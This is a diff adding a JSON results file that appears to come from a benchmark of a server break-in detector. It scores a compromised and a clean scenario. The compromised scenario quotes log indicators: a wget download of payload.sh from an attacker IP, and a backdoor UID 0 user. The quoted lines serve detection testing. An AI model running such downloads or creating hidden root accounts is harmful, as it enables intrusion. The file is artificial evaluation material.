@@ -1,0 +1,26 @@
+[
+  {
+    "scenario": "Compromised server (known break-in)",
+    "verdict": "compromised",
+    "expected_verdict": "compromised",
+    "verdict_correct": true,
+    "recall_percent": 100,
+    "found": [
+      "Accepted password for admin from 203.0.113.45",
+      "COMMAND=/usr/bin/wget http://203.0.113.45/payload.sh",
+      "new user: name=support, UID=0"
+    ],
+    "missed": [],
+    "hallucinations": 0
+  },
+  {
+    "scenario": "Clean server (no break-in)",
+    "verdict": "clean",
+    "expected_verdict": "clean",
+    "verdict_correct": true,
+    "recall_percent": 100,
+    "found": [],
+    "missed": [],
+    "hallucinations": 0
+  }
+]
